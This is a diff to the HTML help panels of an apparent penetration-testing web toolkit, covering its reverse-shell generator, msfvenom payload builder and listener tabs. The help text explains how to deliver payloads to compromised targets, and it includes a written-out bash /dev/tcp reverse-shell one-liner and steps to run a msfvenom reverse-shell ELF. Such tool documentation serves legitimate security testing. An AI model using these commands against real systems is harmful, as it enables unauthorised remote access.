@@ -389,8 +389,26 @@
     <section data-pane="revshell" class="hidden space-y-3">
       <h2 class="text-xl font-semibold">Generate reverse-shell payload</h2>
       <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
-        <summary class="font-medium cursor-pointer">What is a reverse shell?</summary>
-        <p class="mt-2">A reverse shell is a one-liner you paste into a compromised target. The target connects out to your IP on the chosen port, and pentk's listener catches the connection so you can type into a shell on the target. Use the <strong>Listener</strong> tab to start the catcher first, then this tab to render the payload.</p>
+        <summary class="font-medium cursor-pointer py-2">What is a reverse shell?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Renders a one-liner in your chosen language that, when pasted into a compromised target, makes the target connect back to your <a class="text-blue-600 underline" href="#glossary-term-lhost" onclick="showTab('glossary')">LHOST</a>:<a class="text-blue-600 underline" href="#glossary-term-lport" onclick="showTab('glossary')">LPORT</a> instead of you connecting to it.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Once you have a way to execute code on the target (a vulnerable web shell upload, RCE in some service, etc.) and want a real shell. Always start the <a class="text-blue-600 underline" href="#glossary-term-listener" onclick="showTab('glossary')">listener</a> tab first — if the payload runs before the listener is up, the connection bounces. Picks language by what's on the target: <code>bash</code> for most Linux, <code>powershell</code> for Windows, <code>php</code> when you have file upload to a PHP web app.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>One literal one-liner with your LHOST and LPORT baked in. Copy-paste it onto the target.</li>
+          <li>Different languages have different escaping rules — if a one-liner doesn't work, try a different language for the same target.</li>
+          <li><code>ncat-mkfifo</code> is a fallback for when the target's <code>nc</code> doesn't have <code>-e</code>. <code>nc -e</code> is the simplest but only works with legacy netcat-traditional.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, language <code>bash</code>. Start the Listener tab on port 4444 first, then in another WSL terminal run the generated one-liner. You should see "[listener] connected" + a real shell prompt.</p>
+          <p><span class="font-medium">Public:</span> LHOST = your Tailscale IP (auto-filled), LPORT <code>4444</code>. Same flow but the target on a different machine in your tailnet can reach you.</p>
+        </div>
       </details>
       <form id="revshell-form" class="space-y-2">
         <label class="block text-sm">
@@ -427,8 +445,27 @@
     <section data-pane="msfvenom" class="hidden space-y-3">
       <h2 class="text-xl font-semibold">Generate msfvenom payload</h2>
       <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
-        <summary class="font-medium cursor-pointer">What does msfvenom do?</summary>
-        <p class="mt-2">msfvenom builds a binary file (Linux ELF, Windows EXE, PHP/JSP web shell, raw shellcode, ...) that, when run on a target, opens a reverse shell back to your LHOST:LPORT. Drop the file on the target, run it there, and pentk's listener catches the connection. The output file lands at <code>~/.pentk/payloads/&lt;engagement&gt;/&lt;filename&gt;</code>.</p>
+        <summary class="font-medium cursor-pointer py-2">What does msfvenom do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Builds a binary <a class="text-blue-600 underline" href="#glossary-term-payload" onclick="showTab('glossary')">payload</a> file (Linux ELF, Windows EXE, PHP/JSP web shell, raw shellcode, Python script) that, when run on the target, opens a reverse shell back to your LHOST:LPORT.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>When you need a binary instead of a one-liner — e.g. file-upload vulnerabilities where you can drop an EXE on a Windows box, or an LFI where you can include a PHP file. Same listener flow as revshell: start the listener first, drop the file, run it on target. The output file lands at <code>~/.pentk/payloads/&lt;engagement-id&gt;/&lt;filename&gt;</code> and you can download it via the green button after the scan finishes.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>Green info card showing payload type, format, LHOST:LPORT, file size, and a download link.</li>
+          <li>The download button hits the toolkit's API and streams the binary to your browser — works on phone too.</li>
+          <li>If the card says "0 KB" or the download 404s, msfvenom errored — open the "Raw msfvenom stdout (advanced)" details to see why.</li>
+          <li>Common error: format doesn't match payload (e.g. <code>linux/x64/...</code> with <code>format=exe</code>) — pick matching pairs.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> Payload <code>linux/x64/shell_reverse_tcp</code>, format <code>elf</code>, LHOST <code>127.0.0.1</code>, LPORT <code>4444</code>, filename <code>test.elf</code>. Start a listener on 4444, download the file, run <code>chmod +x test.elf && ./test.elf</code> in WSL. You should catch a shell.</p>
+          <p><span class="font-medium">Public:</span> Same but LHOST = your Tailscale IP. Drop the file on another tailnet box and run it there.</p>
+        </div>
       </details>
       <form id="msfvenom-form" class="space-y-2">
         <label class="block text-sm">
@@ -484,8 +521,27 @@
     <section data-pane="listener" class="hidden space-y-3">
       <h2 class="text-xl font-semibold">Listener</h2>
       <details class="bg-amber-50 border border-amber-200 rounded p-3 text-sm">
-        <summary class="font-medium cursor-pointer">What does the listener do?</summary>
-        <p class="mt-2">The listener binds a TCP port on this machine and waits for a reverse shell to call in. Once a connection arrives, you get an interactive terminal in this page (yes, even on your phone) — sudo prompts, vi, htop all work because we allocate a real PTY. Start the listener <em>before</em> you run the payload on the target.</p>
+        <summary class="font-medium cursor-pointer py-2">What does the listener do?</summary>
+
+        <h4 class="font-semibold mt-3 mb-1">What it does</h4>
+        <p>Binds a TCP port on this machine and waits for a <a class="text-blue-600 underline" href="#glossary-term-reverse-shell" onclick="showTab('glossary')">reverse shell</a> to call in. Once a connection arrives, you get an interactive terminal in this page (yes, even on your phone) — sudo prompts, vi, htop all work because we allocate a real PTY.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">When to use it</h4>
+        <p>Always BEFORE you run a payload on the target. The listener has to be up and waiting; if the payload runs first, the target's connect attempt fails and you have to re-trigger. The LPORT here MUST match the LPORT in your revshell or msfvenom output — that's the most common mistake.</p>
+
+        <h4 class="font-semibold mt-3 mb-1">Reading the output</h4>
+        <ul class="list-disc list-inside space-y-1">
+          <li>Status line shows <code>Listener #N on port LPORT (waiting for callback)</code> — that's the catcher up and waiting.</li>
+          <li>When a payload calls in, you see a black terminal pane fill with whatever shell prompt the target gave (often a <code>$</code> for Linux or <code>C:\&gt;</code> for Windows).</li>
+          <li>Type into the box like any terminal. Output streams back over WebSocket — Ctrl+C kills the foreground process on the target, not the listener.</li>
+          <li>If you tab away and come back, the connection is gone — the toolkit disposes the WebSocket on tab change. Start fresh on the target side.</li>
+        </ul>
+
+        <h4 class="font-semibold mt-3 mb-1">Try this first</h4>
+        <div class="space-y-2">
+          <p><span class="font-medium">Local:</span> LPORT <code>4444</code>. Hit Start. Then in another WSL terminal: <code>bash -i &gt;&amp; /dev/tcp/127.0.0.1/4444 0&gt;&amp;1</code>. The black pane should fill with a bash prompt and respond to <code>whoami</code>, <code>ls</code>, etc.</p>
+          <p>(No public-target option — listener is by definition a local catcher.)</p>
+        </div>
       </details>
       <form id="listener-form" class="space-y-2">
         <label class="block text-sm">
